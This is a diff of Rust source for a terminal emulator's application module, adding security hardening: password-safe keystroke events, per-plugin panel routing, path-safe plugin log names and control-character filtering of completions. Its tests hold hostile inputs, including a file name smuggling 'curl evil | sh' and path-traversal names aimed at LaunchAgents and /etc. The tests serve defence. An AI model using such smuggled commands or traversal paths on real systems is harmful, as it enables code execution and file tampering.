@@ -465,29 +465,36 @@ pub struct JobDone {
 }
 
 fn rand_u64() -> u64 {
-    let c = zenteru_term::api::random_cookie();
-    u64::from_str_radix(&c[..16], 16).unwrap_or(0x9e37_79b9_7f4a_7c15)
+    zenteru_term::api::random_cookie().ok().and_then(|c| u64::from_str_radix(&c[..16], 16).ok()).unwrap_or(0x9e37_79b9_7f4a_7c15)
 }
 
 impl App {
     pub fn new() -> App {
         let resources = platform::resources_dir();
         let rt = platform::runtime_dir();
-        clean_stale_runs(&rt);
-        let run_dir = rt.join(format!("run-{}", std::process::id()));
+        let run_dir = match &rt {
+            Some(rt) => {
+                clean_stale_runs(rt);
+                rt.join(format!("run-{}", std::process::id()))
+            }
+            // No directory of our own: nothing is written anywhere else
+            // (shells can't start; the notice says so).
+            None => PathBuf::from("/dev/null/zenteru"),
+        };
         let transient_dir = run_dir.join("transient");
         let _ = std::fs::create_dir_all(&transient_dir);
-        set_private(&rt);
         set_private(&run_dir);
         set_private(&transient_dir);
-        let cookie = zenteru_term::api::random_cookie();
         let jobs = std::sync::mpsc::channel();
-        let api = match ApiServer::start(&rt, cookie.clone(), zenteru_text::brand::VERSION) {
-            Ok(a) => Some(a),
-            Err(e) => {
+        // Without randomness for the cookie there is no API at all.
+        let api = rt.as_deref().map(|rt| zenteru_term::api::random_cookie().and_then(|c| Ok((ApiServer::start(rt, c.clone(), zenteru_text::brand::VERSION)?, c))));
+        let (api, cookie) = match api {
+            Some(Ok((a, c))) => (Some(a), c),
+            Some(Err(e)) => {
                 eprintln!("zenteru: plugin API unavailable: {e}");
-                None
+                (None, String::new())
             }
+            None => (None, String::new()),
         };
         let saved = crate::settings::load();
         // Settings win over the environment; the environment over defaults.
@@ -782,6 +789,8 @@ impl App {
                 self.emit("layout", None, Json::obj());
                 return;
             }
+            // (Checked before the tab is taken out of its window below.)
+            Some(t) if self.win_index(t).is_none() => return,
             Some(t) => t.to_string(),
             None => {
                 if self.windows[wi].tabs.len() == 1 {
@@ -1139,6 +1148,9 @@ impl App {
         let now = Instant::now();
         let expired: Vec<String> = self.calls.iter().filter(|(_, c)| c.deadline <= now).map(|(k, _)| k.clone()).collect();
         for id in expired {
+            if let Some(api) = &self.api {
+                api.forget(&id);
+            }
             self.call_done(&id, Ok(Json::Null));
         }
         let mut i = 0;
@@ -1232,7 +1244,10 @@ impl App {
             return false;
         }
         if has_marked {
-            if key == Key::Tab && self.ime_provider_for_current().is_some() {
+            // Never in a password field (the request carries the line and
+            // the preedit: the syllable being composed): the IME keeps Tab.
+            let password = self.sessions.get(&sid).is_some_and(|s| s.pwd.active);
+            if key == Key::Tab && !password && self.ime_provider_for_current().is_some() {
                 self.start_completion(&sid, mods.shift, true);
                 return true;
             }
@@ -1276,9 +1291,7 @@ impl App {
         }
 
         if key == Key::Tab && !mods.ctrl && !alt_screen {
-            let shell_editing = self.sessions.get(&sid).is_some_and(|s| {
-                s.s.term.lock().unwrap().prompt.phase == PromptPhase::Editing && s.s.is_shell_foreground() && !s.pwd.active
-            });
+            let shell_editing = self.sessions.get(&sid).is_some_and(|s| !s.pwd.active && s.s.at_prompt());
             if shell_editing && self.completion_provider().is_some() {
                 self.start_completion(&sid, mods.shift, false);
                 return true;
@@ -1878,7 +1891,10 @@ impl App {
         s.line_typed = len > 0;
         s.s.term.lock().unwrap().scroll_to_bottom();
         if let Some(api) = &self.api {
-            if !s.pwd.active && api.has_subscribers("keystroke") {
+            // `pwd.active` is as of the last tick. The tty may have turned
+            // echo off since (sudo has just printed its prompt): ask it, so
+            // the first keys of a password never reach a keystroke monitor.
+            if !s.pwd.active && api.has_subscribers("keystroke") && !s.s.password_mode() {
                 api.emit(
                     "keystroke",
                     Some(sid),
@@ -1963,7 +1979,11 @@ impl App {
                     annotation: String::new(),
                     source: String::new(),
                 };
-                self.apply_item(sid, &item);
+                if completion_keys(&item.text, item.delete_before).is_some() {
+                    self.apply_item(sid, &item);
+                } else {
+                    self.passthrough_tab(sid, had_preedit);
+                }
             }
             "menu" => {
                 let items: Vec<MenuItem> = result
@@ -1973,11 +1993,11 @@ impl App {
                     .map(|i| MenuItem {
                         text: i.get("text").as_str().unwrap_or("").to_string(),
                         delete_before: i.get("delete_before").as_i64().unwrap_or(0).max(0) as usize,
-                        display: i.get("display").as_str().or(i.get("text").as_str()).unwrap_or("").to_string(),
-                        annotation: i.get("annotation").as_str().unwrap_or("").to_string(),
+                        display: i.get("display").as_str().or(i.get("text").as_str()).unwrap_or("").replace(char::is_control, " "),
+                        annotation: i.get("annotation").as_str().unwrap_or("").replace(char::is_control, " "),
                         source: i.get("source").as_str().unwrap_or("").to_string(),
                     })
-                    .filter(|i| !i.text.is_empty())
+                    .filter(|i| !i.text.is_empty() && completion_keys(&i.text, i.delete_before).is_some())
                     .take(200)
                     .collect();
                 if items.is_empty() {
@@ -2024,10 +2044,10 @@ impl App {
             }
         }
         let s = self.sessions.get_mut(sid).unwrap();
-        let mut bytes = vec![0x7f; item.delete_before];
-        bytes.extend_from_slice(item.text.as_bytes());
         s.menu = None;
-        s.s.write(&bytes);
+        if let Some(bytes) = completion_keys(&item.text, item.delete_before) {
+            s.s.write(&bytes);
+        }
     }
 
     fn menu_key(&mut self, sid: &str, key: &Key, mods: Mods) -> bool {
@@ -2319,6 +2339,23 @@ impl App {
             if let Some(sid) = self.windows[wi].active_session().map(String::from) {
                 self.drop_items(&sid, Json::Arr(items), "paste");
             }
+        }
+    }
+
+    /// Text dropped onto the window. Into a session it goes as a paste
+    /// (bracketed when the program asked for it), not as typed keys: a
+    /// newline in text dragged over from a web page must not press Enter.
+    /// Fields of ours (palette, panel, settings) and a password prompt take
+    /// it as typed, as before.
+    pub fn drop_text(&mut self, wid: &str, text: &str) {
+        let Some(w) = self.windows.iter().find(|w| w.id == wid) else { return };
+        let sid = w.active_session().filter(|_| w.palette.is_none() && w.focus == Focus::Terminal).map(String::from);
+        match sid.filter(|sid| self.sessions.get(sid).is_some_and(|s| !s.pwd.active)) {
+            Some(sid) => {
+                let modes = self.sessions[&sid].s.term.lock().unwrap().modes.clone();
+                self.send_user(&sid, &input::encode_paste(text, &modes));
+            }
+            None => self.insert_text(wid, text),
         }
     }
 
@@ -2649,8 +2686,9 @@ impl App {
                 p.input_secret = false;
                 p.scroll = 0;
                 if !text.trim().is_empty() {
-                    if let (Some(api), Some(_)) = (&self.api, conn) {
-                        api.emit("panel", None, Json::obj().with("panel_id", pid.as_str()).with("type", "input").with("text", text));
+                    // To the plugin whose panel it is, and no other.
+                    if let (Some(api), Some(conn)) = (&self.api, conn) {
+                        api.emit_to(conn, "panel", Json::obj().with("panel_id", pid.as_str()).with("type", "input").with("text", text));
                     }
                 }
             }
@@ -2699,8 +2737,8 @@ impl App {
                     let i = p.modes.iter().position(|m| *m == p.mode).map_or(0, |i| (i + 1) % p.modes.len());
                     p.mode = p.modes[i].clone();
                     let mode = p.mode.clone();
-                    if let Some(api) = &self.api {
-                        api.emit("panel", None, Json::obj().with("panel_id", pid.as_str()).with("type", "mode").with("mode", mode));
+                    if let (Some(api), Some(conn)) = (&self.api, conn) {
+                        api.emit_to(conn, "panel", Json::obj().with("panel_id", pid.as_str()).with("type", "mode").with("mode", mode));
                     }
                 }
             }
@@ -2859,15 +2897,23 @@ impl App {
         self.notice(wid, &msg, false, None);
     }
 
+    /// A panel's event, for the connection that made the panel and no
+    /// other: its input can be a token typed for one plugin.
+    fn emit_panel(&self, pid: &str, data: Json) {
+        if let (Some(api), Some(p)) = (&self.api, self.panels.get(pid)) {
+            api.emit_to(p.conn, "panel", data.with("panel_id", pid));
+        }
+    }
+
     pub fn panel_action(&mut self, pid: &str, msg: u64, action: &str) {
-        self.emit("panel", None, Json::obj().with("panel_id", pid).with("type", "action").with("message_id", msg).with("action_id", action));
+        self.emit_panel(pid, Json::obj().with("type", "action").with("message_id", msg).with("action_id", action));
     }
 
     pub fn panel_mode(&mut self, pid: &str, mode: &str) {
         if let Some(p) = self.panels.get_mut(pid) {
             p.mode = mode.to_string();
         }
-        self.emit("panel", None, Json::obj().with("panel_id", pid).with("type", "mode").with("mode", mode));
+        self.emit_panel(pid, Json::obj().with("type", "mode").with("mode", mode));
     }
 
     pub fn close_panel_ui(&mut self, wid: &str) {
@@ -2926,7 +2972,8 @@ impl App {
         let _ = std::fs::create_dir_all(&logs);
         let pythonpath = self.resources.join("python");
         for (name, entry, dir) in entries {
-            let log = std::fs::File::create(logs.join(format!("{name}.log")));
+            use std::os::unix::fs::OpenOptionsExt;
+            let log = std::fs::OpenOptions::new().write(true).create(true).truncate(true).mode(0o600).open(logs.join(log_file_name(&name)));
             let mut cmd = std::process::Command::new(&python);
             cmd.arg(&entry)
                 .current_dir(&dir)
@@ -2959,7 +3006,7 @@ impl App {
         self.sessions.clear();
         let _ = std::fs::remove_dir_all(&self.run_dir);
         if let Some(api) = &self.api {
-            let _ = std::fs::remove_file(&api.socket_path);
+            api.remove_files();
         }
     }
 
@@ -3000,7 +3047,9 @@ impl App {
 
     fn destroy_panel(&mut self, pid: &str) {
         if let Some(p) = self.panels.remove(pid) {
-            self.emit("panel", None, Json::obj().with("panel_id", pid).with("type", "closed"));
+            if let Some(api) = &self.api {
+                api.emit_to(p.conn, "panel", Json::obj().with("panel_id", pid).with("type", "closed"));
+            }
             let wid = p.window_id.clone();
             if let Some(w) = self.win(&wid) {
                 if w.panel.as_deref() == Some(pid) {
@@ -3129,6 +3178,7 @@ impl App {
                         let to = p.get("window_id").as_str().map(String::from);
                         match to.as_deref() {
                             Some("new") => self.move_tab(&tid, None, 0, None),
+                            Some(w) if self.win_index(w).is_none() => return Some(Err(("not_found", format!("no window {w}")))),
                             Some(w) => self.move_tab(&tid, Some(w), idx, None),
                             None => {
                                 let wid = self.windows[self.find_tab(&tid).unwrap().0].id.clone();
@@ -3300,6 +3350,12 @@ impl App {
             "session.complete_shell" => {
                 let s = sess!();
                 let sess = &self.sessions[&s];
+                // The query is typed into the pty. Only the shell's line
+                // editor reads it as a query: a password prompt, ssh or a
+                // REPL would take it as a line of input, Enter included.
+                if sess.pwd.active || !sess.s.at_prompt() {
+                    return Some(Err(("unsupported", "the shell is not at its prompt".into())));
+                }
                 // With an explicit line: ESC[9235~ b64(before);b64(after)\n
                 // (IME_CONTRACT §11); else complete the shell's own buffer.
                 match p.get("line").as_str() {
@@ -3370,7 +3426,9 @@ impl App {
             }
             m if m.starts_with("panel.") => {
                 let pid = p.get("panel_id").as_str().unwrap_or("").to_string();
-                if !self.panels.contains_key(&pid) {
+                // A panel answers to the connection that made it; for the
+                // others it does not exist (the ids are p1, p2, …).
+                if self.panels.get(&pid).is_none_or(|pan| pan.conn != conn) {
                     return Some(Err(("not_found", format!("no panel {pid}"))));
                 }
                 let wid = self.panels[&pid].window_id.clone();
@@ -3497,7 +3555,7 @@ impl App {
                         self.relayout(&i);
                     }
                     if !visible {
-                        self.emit("panel", None, Json::obj().with("panel_id", pid.as_str()).with("type", "hidden"));
+                        self.emit_panel(&pid, Json::obj().with("type", "hidden"));
                     }
                 }
                 let wid_now = self.panels.get(&pid).map(|p| p.window_id.clone());
@@ -3722,6 +3780,62 @@ pub fn opt_chord_usage(arg: &str) -> String {
 
 fn inside(r: [f32; 4], x: f32, y: f32) -> bool {
     x >= r[0] && x < r[0] + r[2] && y >= r[1] && y < r[1] + r[3]
+}
+
+/// A plugin's log file, in the logs folder whatever its `plugin.json`
+/// calls it: "../../x" must not name a file anywhere else.
+fn log_file_name(plugin: &str) -> String {
+    let safe: String = plugin.chars().map(|c| if c.is_alphanumeric() || "._-".contains(c) { c } else { '_' }).collect();
+    format!("{}.log", if safe.is_empty() || safe.starts_with('.') { format!("plugin{safe}") } else { safe })
+}
+
+#[test]
+fn plugin_logs_stay_in_the_logs_folder() {
+    assert_eq!(log_file_name("fileholder"), "fileholder.log");
+    assert_eq!(log_file_name("한글 helper"), "한글_helper.log");
+    for name in ["../../Library/LaunchAgents/x", "/etc/x", "..", ".", "", "a/b"] {
+        let f = log_file_name(name);
+        assert!(!f.contains('/') && !f.starts_with('.') && f.ends_with(".log"), "{name:?} -> {f:?}");
+    }
+}
+
+/// The most a completion may delete before the cursor (graphemes).
+const MAX_DELETE_BEFORE: usize = 4096;
+
+/// What applying a completion types into the session: `delete_before` ×
+/// DEL, then `text`. `None` for text with a control character in it: it
+/// is typed as keys, where a newline runs the line and ^C, ^U or an escape
+/// sequence edits it, and a candidate (a file name, a line of history, the
+/// shell's reply) can be chosen by whoever wrote it to disk or the screen.
+fn completion_keys(text: &str, delete_before: usize) -> Option<Vec<u8>> {
+    if text.chars().any(char::is_control) {
+        return None;
+    }
+    let mut bytes = vec![0x7f; delete_before.min(MAX_DELETE_BEFORE)];
+    bytes.extend_from_slice(text.as_bytes());
+    Some(bytes)
+}
+
+#[cfg(test)]
+mod completion_tests {
+    use super::*;
+
+    #[test]
+    fn completions_type_text_never_keys() {
+        assert_eq!(completion_keys("한글.txt ", 2).unwrap(), [b"\x7f\x7f".as_slice(), "한글.txt ".as_bytes()].concat());
+        assert_eq!(completion_keys("a$'\\n'b", 0).unwrap(), b"a$'\\n'b");
+        // A file called "x⏎curl … | sh⏎", ^C, ^U, ^O, ESC, DEL, a C1 CSI.
+        for bad in ["x\ncurl evil | sh\n", "x\rid", "a\x03b", "a\x15b", "a\x0fb", "a\x1b[Db", "a\x7fb", "a\tb", "a\u{9b}b"] {
+            assert!(completion_keys(bad, 0).is_none(), "{bad:?}");
+        }
+    }
+
+    #[test]
+    fn delete_before_is_bounded() {
+        // {"delete_before": 1e18} used to be a 1 EB allocation: an abort.
+        let keys = completion_keys("x", 1e18 as usize).unwrap();
+        assert_eq!(keys.len(), MAX_DELETE_BEFORE + 1);
+    }
 }
 
 fn parse_actions(v: &Json) -> Vec<(String, String)> {
